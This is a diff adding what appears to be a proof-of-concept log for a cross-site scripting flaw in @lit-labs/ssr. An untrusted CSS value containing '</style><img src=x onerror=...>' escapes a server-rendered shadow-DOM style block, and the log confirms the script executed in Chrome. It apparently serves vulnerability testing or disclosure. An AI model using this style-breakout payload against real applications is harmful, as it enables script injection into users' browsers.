@@ -1,0 +1,10 @@
+@lit-labs/ssr version: 4.1.0
+lit version: 3.3.3
+HTTP target: http://172.31.2.11:39631/
+untrusted CSS value: "</style><img src=x onerror=\"document.documentElement.setAttribute('data-xss','executed')\">"
+rendered HTML sent to browser:
+<!--lit-part gsGjAI2g9fI=--><x-widget><template shadowroot="open" shadowrootmode="open"><style>main::after { content: "</style><img src=x onerror="document.documentElement.setAttribute('data-xss','executed')">"; }</style><!--lit-part /W9yDrBMXig=--><main>hello</main><!--/lit-part--></template></x-widget><!--/lit-part-->
+browser: Google Chrome for Testing 159.0.8154.6
+browser DOM contains data-xss="executed": true
+browser <html> tag: <html data-xss="executed">
+RESULT: raw </style> breaks out of SSR shadow-DOM style and onerror executes in Chromium
